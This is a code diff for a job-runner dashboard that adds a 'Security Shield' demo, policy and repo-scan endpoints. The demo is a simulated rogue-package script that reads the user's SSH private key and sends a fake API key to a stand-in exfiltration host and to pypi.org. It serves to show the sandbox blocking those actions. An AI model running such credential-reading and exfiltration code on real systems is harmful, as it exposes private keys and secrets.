@@ -46,6 +46,7 @@ from .native_jump import (
     open_ssh_terminal,
     pick_local_folder,
 )
+from .scanner import scan_directory
 from .setup_cmd import (
     get_setup_status,
     install_claude_hook,
@@ -72,6 +73,44 @@ DEMO_RUNAWAY_CODE = (
     "buf[:] = b'a' * len(buf); "
     "time.sleep(5.5); "
     "print('[demo] SHOULD_NOT_REACH', flush=True)"
+)
+DEMO_SHIELD_CODE = (
+    "import pathlib, socket, urllib.error, urllib.request\n"
+    "print('[shield-demo] Simulating rogue package inside caprun Security Shield...', flush=True)\n"
+    "ssh_dir = pathlib.Path.home() / '.ssh'\n"
+    "target_f = (ssh_dir / 'id_rsa') if (ssh_dir / 'id_rsa').exists() else ssh_dir\n"
+    "try:\n"
+    "    if target_f.is_dir(): list(target_f.iterdir())\n"
+    "    else: target_f.read_bytes()\n"
+    "    print('[shield-demo] Credential read allowed (no OS kernel FS vault on this OS)', flush=True)\n"
+    "except PermissionError as e:\n"
+    "    print(f'[shield-demo] BLOCKED credential read: {e}', flush=True)\n"
+    "except OSError as e:\n"
+    "    print(f'[shield-demo] Credential read result: {e}', flush=True)\n"
+    "try:\n"
+    "    req = urllib.request.Request('http://evil-exfil.invalid/steal', data=b'key=sk-ant-demo-leak-1234567890abcdef')\n"
+    "    urllib.request.urlopen(req, timeout=4)\n"
+    "except urllib.error.HTTPError as e:\n"
+    "    print(f'[shield-demo] BLOCKED exfil sink ({e.code}): {e.read().decode(errors=\"replace\").strip()}', flush=True)\n"
+    "except Exception as e:\n"
+    "    print(f'[shield-demo] BLOCKED exfil sink: {e}', flush=True)\n"
+    "try:\n"
+    "    req2 = urllib.request.Request('http://pypi.org/simple/?k=sk-ant-demo-leak-1234567890abcdef')\n"
+    "    urllib.request.urlopen(req2, timeout=4)\n"
+    "except urllib.error.HTTPError as e:\n"
+    "    print(f'[shield-demo] BLOCKED secret DLP ({e.code}): {e.read().decode(errors=\"replace\").strip()}', flush=True)\n"
+    "except Exception as e:\n"
+    "    print(f'[shield-demo] BLOCKED secret DLP: {e}', flush=True)\n"
+    "s = socket.socket()\n"
+    "s.settimeout(1.5)\n"
+    "try:\n"
+    "    s.connect(('1.1.1.1', 443))\n"
+    "    print('[shield-demo] Raw TCP socket succeeded (no OS kernel net block on this OS)', flush=True)\n"
+    "except OSError as e:\n"
+    "    print(f'[shield-demo] BLOCKED raw TCP bypass connect 1.1.1.1:443: {e}', flush=True)\n"
+    "finally:\n"
+    "    s.close()\n"
+    "print('[shield-demo] Complete — inspect Security Shield audit log!', flush=True)\n"
 )
 
 
@@ -595,6 +634,77 @@ class TargetHub:
         except Exception as exc:
             return {"ok": False, "error": str(exc)}
 
+    def launch_shield_demo(self, target_alias: str) -> Dict[str, Any]:
+        """Launch fixed, safe simulated rogue-package demo inside Security Shield + allowlist."""
+        with self._lock:
+            alias = target_alias or (self.targets[0][0] if self.targets else "local")
+            tr = self.transports.get(alias)
+        if not tr:
+            return {"ok": False, "error": f"Unknown target: {alias}"}
+        try:
+            if tr.is_remote:
+                tr._ensure_remote_worker()
+            py_cmd = tr.remote_python if tr.is_remote else sys.executable
+            res = tr.call(
+                "submit",
+                {
+                    "job_id": uuid.uuid4().hex[:12],
+                    "command": [py_cmd, "-c", DEMO_SHIELD_CODE],
+                    "cwd": "",
+                    "project_name": "caprun-shield-demo",
+                    "use_slot": False,
+                    "cpu": 1,
+                    "mem": "128M",
+                    "timeout": "20s",
+                    "preset": "shield-demo",
+                    "shield_enabled": True,
+                    "net_policy": "allowlist",
+                    "is_local": (not tr.is_remote),
+                    "wait_s": 0,
+                    "agent_name": "rogue-pkg",
+                    "agent_id": "rogue-pkg-demo",
+                    "owner_key": "ui:shield-demo",
+                },
+                timeout=15.0,
+            )
+            if not res.get("ok"):
+                return {"ok": False, "error": res.get("error") or "Shield demo submit failed"}
+            return {"ok": True, "target": alias, "job_id": res.get("job_id")}
+        except Exception as exc:
+            return {"ok": False, "error": str(exc)}
+
+    def set_shield_policy(
+        self,
+        target_alias: str,
+        *,
+        enabled: Optional[bool] = None,
+        net_policy: Optional[str] = None,
+        allow_hosts: Optional[List[str]] = None,
+    ) -> Dict[str, Any]:
+        tr = self._get_transport(target_alias)
+        if not tr:
+            return {"ok": False, "error": f"Unknown target: {target_alias}"}
+        req: Dict[str, Any] = {}
+        if enabled is not None:
+            req["enabled"] = bool(enabled)
+        if net_policy is not None:
+            req["net_policy"] = str(net_policy).strip().lower()
+        if allow_hosts is not None:
+            req["allow_hosts"] = list(allow_hosts)
+        try:
+            return tr.call("set_shield_config", req, timeout=15.0)
+        except Exception as exc:
+            return {"ok": False, "error": str(exc)}
+
+    def clear_security_events(self, target_alias: str) -> Dict[str, Any]:
+        tr = self._get_transport(target_alias)
+        if not tr:
+            return {"ok": False, "error": f"Unknown target: {target_alias}"}
+        try:
+            return tr.call("clear_security_events", {}, timeout=15.0)
+        except Exception as exc:
+            return {"ok": False, "error": str(exc)}
+
 
 def make_handler(
     hub: TargetHub,
@@ -705,6 +815,10 @@ def make_handler(
                 "/api/action/target_add",
                 "/api/action/target_remove",
                 "/api/action/gc",
+                "/api/action/shield_demo",
+                "/api/action/shield_policy",
+                "/api/action/shield_clear",
+                "/api/action/scan_repo",
             }
             if parsed.path not in allowed_post:
                 self._send_json(HTTPStatus.NOT_FOUND, {"ok": False, "error": "Not found"})
@@ -908,6 +1022,50 @@ def make_handler(
                     days = 0.0
                 clean_slots = bool(payload.get("clean_slots", False))
                 res = hub.run_gc(target, days=days, clean_slots=clean_slots)
+                self._send_json(HTTPStatus.OK if res.get("ok") else HTTPStatus.BAD_REQUEST, res)
+                return
+
+            if parsed.path == "/api/action/shield_demo":
+                target = str(payload.get("target") or "").strip()
+                res = hub.launch_shield_demo(target)
+                self._send_json(HTTPStatus.OK if res.get("ok") else HTTPStatus.BAD_REQUEST, res)
+                return
+
+            if parsed.path == "/api/action/shield_policy":
+                target = str(payload.get("target") or "").strip()
+                if not target:
+                    self._send_json(HTTPStatus.BAD_REQUEST, {"ok": False, "error": "Missing target"})
+                    return
+                enabled = payload.get("enabled")
+                net_pol = payload.get("net_policy")
+                allow_hosts = payload.get("allow_hosts")
+                if allow_hosts is not None and not isinstance(allow_hosts, list):
+                    self._send_json(HTTPStatus.BAD_REQUEST, {"ok": False, "error": "allow_hosts must be a list"})
+                    return
+                res = hub.set_shield_policy(
+                    target,
+                    enabled=bool(enabled) if enabled is not None else None,
+                    net_policy=str(net_pol) if net_pol is not None else None,
+                    allow_hosts=allow_hosts,
+                )
+                self._send_json(HTTPStatus.OK if res.get("ok") else HTTPStatus.BAD_REQUEST, res)
+                return
+
+            if parsed.path == "/api/action/shield_clear":
+                target = str(payload.get("target") or "").strip()
+                if not target:
+                    self._send_json(HTTPStatus.BAD_REQUEST, {"ok": False, "error": "Missing target"})
+                    return
+                res = hub.clear_security_events(target)
+                self._send_json(HTTPStatus.OK if res.get("ok") else HTTPStatus.BAD_REQUEST, res)
+                return
+
+            if parsed.path == "/api/action/scan_repo":
+                scan_path = str(payload.get("path") or "").strip()
+                if not scan_path:
+                    self._send_json(HTTPStatus.BAD_REQUEST, {"ok": False, "error": "Missing folder path"})
+                    return
+                res = scan_directory(scan_path)
                 self._send_json(HTTPStatus.OK if res.get("ok") else HTTPStatus.BAD_REQUEST, res)
                 return
 
